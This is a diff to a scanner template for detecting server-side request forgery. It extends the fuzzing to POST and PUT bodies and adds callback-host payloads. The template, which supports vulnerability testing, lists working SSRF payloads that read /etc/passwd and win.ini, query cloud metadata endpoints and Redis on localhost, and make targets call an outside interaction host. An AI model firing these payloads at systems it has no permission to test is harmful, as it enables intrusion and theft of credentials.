@@ -2,22 +2,30 @@ id: response-ssrf
 
 info:
   name: Full Response SSRF Detection
-  author: pdteam,pwnhxl,j4vaovo
+  author: pdteam,pwnhxl,j4vaovo,AmirHossein Raeisi
   severity: high
   reference:
     - https://github.com/bugcrowd/HUNT/blob/master/ZAP/scripts/passive/SSRF.py
-  tags: ssrf,dast
+  metadata:
+    max-request: 12
+  tags: ssrf,dast,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
-
+  - pre-condition:
+      - type: dsl
+        dsl:
+          - 'method == "GET"'
+          - 'method == "POST"'
+          - 'method == "PUT"'
     payloads:
       ssrf:
         - 'http://{{interactsh-url}}'
         - 'http://{{FQDN}}.{{interactsh-url}}'
+        - 'http://{{FQDN}}@{{interactsh-url}}'
+        - 'http://{{interactsh-url}}#{{FQDN}}'
         - 'http://{{RDN}}.{{interactsh-url}}'
+        - 'http://{{RDN}}@{{interactsh-url}}'
+        - 'http://{{interactsh-url}}#{{RDN}}'
         - 'file:////./etc/./passwd'
         - 'file:///c:/./windows/./win.ini'
         - 'http://metadata.tencentyun.com/latest/meta-data/'
@@ -29,7 +37,9 @@ http:
         - 'dict://127.0.0.1:6379/info'
 
     fuzzing:
-      - part: query
+      - parts:
+          - query
+          - body
         mode: single
         keys:
           - callback
@@ -65,7 +75,9 @@ http:
         fuzz:
           - "{{ssrf}}"
 
-      - part: query
+      - parts:
+          - query
+          - body
         mode: single
         values:
           - "(https|http|file)(%3A%2F%2F|://)(.*?)"
@@ -125,3 +137,4 @@ http:
         part: body
         regex:
           - 'id[\s\S]+interfaces\/'
+# digest: 490a0046304402204b55b88881395115ce6ea6f288a4f3057f24fa3960272b2b44de0d62f1d81b67022002e37a5632b3861ddab6fcb0c4e57f15be028fddb01e142b24fda2f39405d7a0:922c64590222798bb761d5b6d8e72950
